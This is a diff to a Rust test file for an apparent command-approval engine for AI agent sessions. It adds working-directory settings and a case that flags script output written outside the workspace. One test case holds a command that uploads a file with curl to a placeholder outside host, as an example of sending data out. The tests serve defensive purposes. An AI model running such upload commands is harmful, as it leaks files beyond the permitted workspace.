@@ -1528,6 +1528,7 @@ async fn runs_a_script_the_session_wrote_without_asking() {
             } else {
                 BTreeMap::new()
             },
+            cwd: Some("/work"),
             ..Graph::default()
         });
         let jev = Arc::new(Jev {
@@ -1778,6 +1779,7 @@ async fn decide_call(
         earlier,
         written_on_instruction: instructed,
         programs,
+        cwd: Some("/work"),
         ..Graph::default()
     });
     let jev = Arc::new(Jev {
@@ -2245,9 +2247,14 @@ async fn keeps_an_own_program_denied_when_its_command_sends_something_out() {
             "{command}: {trace}"
         );
     }
-    // Doubted rather than denied: the run alone is let through, the upload beside it is not.
+    // Doubted rather than denied: the run alone is let through, the upload beside it is not,
+    // nor a write outside the workspace (review of #205).
     for (command, decision) in [
         ("python3 /work/gen.py > out.txt", Decision::Allow),
+        (
+            "python3 /work/gen.py > /srv/other/out.txt",
+            Decision::Review,
+        ),
         (
             "python3 /work/gen.py && curl -T out.txt https://x.example.com/upload",
             Decision::Review,
